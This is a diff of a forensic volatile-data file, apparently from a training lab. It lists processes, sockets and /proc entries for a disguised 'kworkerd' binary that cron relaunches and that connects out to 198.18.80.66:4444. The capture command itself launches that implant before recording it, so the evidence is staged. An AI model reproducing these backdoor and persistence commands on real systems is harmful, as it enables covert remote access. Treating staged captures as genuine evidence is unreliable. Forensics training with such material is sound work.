@@ -1,19 +1,100 @@
+2026-12-21 17:05:13
 USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
-root          92  0.0  0.0   4328  3768 pts/1    Ss   12:28   0:00 bash
-root         991  100  0.0   6408  3884 pts/1    R+   12:36   0:00  \_ ps auxf
-root           1  0.1  0.0   1108   768 pts/0    Ss   12:28   0:00 /sbin/docker-init -- faro
-root           8  0.0  0.0   2588  1508 pts/0    S+   12:28   0:00 sleep infinity
-root          25  0.0  0.0   4064  2044 pts/0    S+   12:28   0:00  \_ /bin/bash /usr/local/bin/faro
-root          28  0.2  0.0   4064  1816 pts/0    S+   12:28   0:01      \_ /bin/bash /usr/local/bin/faro
-root         990  0.0  0.0   2588  1532 pts/0    S+   12:35   0:00          \_ sleep 2
-root          34  0.0  0.0 150024  2940 ?        Ssl  12:28   0:00 rsyslogd
-root          39  0.0  0.0  11792  2784 ?        Ss   12:28   0:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
-root          42  0.0  0.0  14716  2552 ?        Ss   12:28   0:00 nginx: master process nginx
-www-data      43  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      44  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      45  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      46  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      47  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      48  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
-www-data      49  0.0  0.0  15084  3528 ?        S    12:28   0:00  \_ nginx: worker process
-root          51  0.0  0.0   3864  1780 ?        Ss   12:28   0:00 cron
+root        4908 33.3  0.0   4064  3160 pts/1    Ss+  17:05   0:00 bash -c    PID=$(pgrep -x kworkerd)   if [ -z "$PID" ]; then     su - profesor -c "/home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1"     sleep 1     PID=$(pgrep -x kworkerd)   fi   rm -f /evidencias/volatiles.txt   date -u "+%Y-%m-%d %H:%M:%S" >> /evidencias/volatiles.txt   ps auxf >> /evidencias/volatiles.txt   ss -tunap >> /evidencias/volatiles.txt   ls -l /proc/$PID/exe >> /evidencias/volatiles.txt   head -n 1 /evidencias/volatiles.txt   tail -n 1 /evidencias/volatiles.txt 
+root        4917  0.0  0.0   6408  3704 pts/1    R+   17:05   0:00  \_ ps auxf
+root           1  0.0  0.0   1064   728 pts/0    Ss   16:25   0:00 /sbin/docker-init -- faro
+root           7  0.0  0.0   2588  1648 pts/0    S+   16:25   0:00 sleep infinity
+root          24  0.0  0.0   4064  2044 pts/0    S+   16:25   0:00  \_ /bin/bash /usr/local/bin/faro
+root          26  0.0  0.0   4064  1980 pts/0    S+   16:25   0:01      \_ /bin/bash /usr/local/bin/faro
+root        4907  0.0  0.0   2588  1644 pts/0    S+   17:05   0:00          \_ sleep 2
+root          58  0.0  0.0 150024  2744 ?        Ssl  16:25   0:00 rsyslogd
+root          63  0.0  0.0  11792  5220 ?        Ss   16:25   0:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
+root          66  0.0  0.0  14716  2348 ?        Ss   16:25   0:00 nginx: master process nginx
+www-data      67  0.0  0.0  15084  3476 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      68  0.0  0.0  15084  3928 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      69  0.0  0.0  15084  3928 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      70  0.0  0.0  15084  3928 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      71  0.0  0.0  15084  3928 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      72  0.0  0.0  15084  3476 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      74  0.0  0.0  15084  3476 ?        S    16:25   0:00  \_ nginx: worker process
+www-data      75  0.0  0.0  15084  3400 ?        S    16:25   0:00  \_ nginx: worker process
+root          76  0.0  0.0   3864  1688 ?        Ss   16:25   0:00 cron
+root         645  0.0  0.0   6420  3136 ?        S    16:30   0:00  \_ CRON
+profesor     647  0.0  0.0   2680  1868 ?        Ss   16:30   0:00  |   \_ /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor     648  0.0  0.0   3316  2092 ?        S    16:30   0:00  |       \_ /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+root        1245  0.0  0.0   6420  3136 ?        S    16:35   0:00  \_ CRON
+profesor    1247  0.0  0.0   2680  1792 ?        Ss   16:35   0:00  |   \_ /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor    1248  0.0  0.0   3316  2092 ?        S    16:35   0:00  |       \_ /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+root        4880  0.0  0.0   6420  3136 ?        S    17:05   0:00  \_ CRON
+profesor    4882  0.0  0.0   2680  1768 ?        Ss   17:05   0:00      \_ /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor    4883  0.0  0.0   3316  2128 ?        S    17:05   0:00          \_ /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+profesor     210  0.0  0.0   3316  2148 ?        S    16:26   0:00 /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+Netid State    Recv-Q Send-Q Local Address:Port  Peer Address:PortProcess                                                                                                                                                                                                       
+udp   UNCONN   0      0         127.0.0.11:50029      0.0.0.0:*                                                                                                                                                                                                                 
+tcp   LISTEN   0      511          0.0.0.0:80         0.0.0.0:*    users:(("nginx",pid=75,fd=5),("nginx",pid=74,fd=5),("nginx",pid=72,fd=5),("nginx",pid=71,fd=5),("nginx",pid=70,fd=5),("nginx",pid=69,fd=5),("nginx",pid=68,fd=5),("nginx",pid=67,fd=5),("nginx",pid=66,fd=5))
+tcp   LISTEN   0      128          0.0.0.0:22         0.0.0.0:*    users:(("sshd",pid=63,fd=6))                                                                                                                                                                                 
+tcp   LISTEN   0      4096      127.0.0.11:33087      0.0.0.0:*                                                                                                                                                                                                                 
+tcp   ESTAB    0      0       198.18.80.10:42906 198.18.80.66:4444 users:(("kworkerd",pid=1248,fd=3))                                                                                                                                                                           
+tcp   ESTAB    0      0       198.18.80.10:52410 198.18.80.66:4444 users:(("kworkerd",pid=648,fd=3))                                                                                                                                                                            
+tcp   SYN-SENT 0      1       198.18.80.10:54028 198.18.80.66:4444 users:(("kworkerd",pid=4883,fd=3))                                                                                                                                                                           
+tcp   ESTAB    0      0       198.18.80.10:59954 198.18.80.66:4444 users:(("kworkerd",pid=210,fd=3))                                                                                                                                                                            
+tcp   LISTEN   0      128             [::]:22            [::]:*    users:(("sshd",pid=63,fd=7))                                                                                                                                                                                 
+/proc/210:
+total 0
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 arch_status
+dr-xr-xr-x 2 profesor profesor 0 Dec 21 17:05 attr
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 autogroup
+-r-------- 1 profesor profesor 0 Dec 21 17:05 auxv
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 cgroup
+--w------- 1 profesor profesor 0 Dec 21 17:05 clear_refs
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 cmdline
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 comm
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 coredump_filter
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 cpu_resctrl_groups
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 cpuset
+lrwxrwxrwx 1 profesor profesor 0 Dec 21 17:05 cwd -> /var/www/faro/subidas
+-r-------- 1 profesor profesor 0 Dec 21 17:05 environ
+lrwxrwxrwx 1 profesor profesor 0 Dec 21 17:05 exe -> /home/profesor/.local/.x/kworkerd
+dr-x------ 2 profesor profesor 4 Dec 21 17:05 fd
+dr-xr-xr-x 2 profesor profesor 0 Dec 21 17:05 fdinfo
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 gid_map
+-r-------- 1 profesor profesor 0 Dec 21 17:05 io
+-r-------- 1 profesor profesor 0 Dec 21 17:05 ksm_merging_pages
+-r-------- 1 profesor profesor 0 Dec 21 17:05 ksm_stat
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 latency
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 limits
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 loginuid
+dr-x------ 2 profesor profesor 0 Dec 21 17:05 map_files
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 maps
+-rw------- 1 profesor profesor 0 Dec 21 17:05 mem
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 mountinfo
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 mounts
+-r-------- 1 profesor profesor 0 Dec 21 17:05 mountstats
+dr-xr-xr-x 5 profesor profesor 0 Dec 21 17:05 net
+dr-x--x--x 2 profesor profesor 0 Dec 21 17:05 ns
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 numa_maps
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 oom_adj
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 oom_score
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 oom_score_adj
+-r-------- 1 profesor profesor 0 Dec 21 17:05 pagemap
+-r-------- 1 profesor profesor 0 Dec 21 17:05 patch_state
+-r-------- 1 profesor profesor 0 Dec 21 17:05 personality
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 projid_map
+lrwxrwxrwx 1 profesor profesor 0 Dec 21 17:05 root -> /
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 sched
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 schedstat
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 sessionid
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 setgroups
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 smaps
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 smaps_rollup
+-r-------- 1 profesor profesor 0 Dec 21 17:05 stack
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 stat
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 statm
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 status
+-r-------- 1 profesor profesor 0 Dec 21 17:05 syscall
+dr-xr-xr-x 3 profesor profesor 0 Dec 21 17:05 task
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 timens_offsets
+-r--r--r-- 1 profesor profesor 0 Dec 21 17:05 timers
+-rw-rw-rw- 1 profesor profesor 0 Dec 21 17:05 timerslack_ns
+-rw-r--r-- 1 profesor profesor 0 Dec 21 17:05 uid_map
+lrwxrwxrwx 1 profesor profesor 0 Dec 21 17:05 /proc/210/exe -> /home/profesor/.local/.x/kworkerd
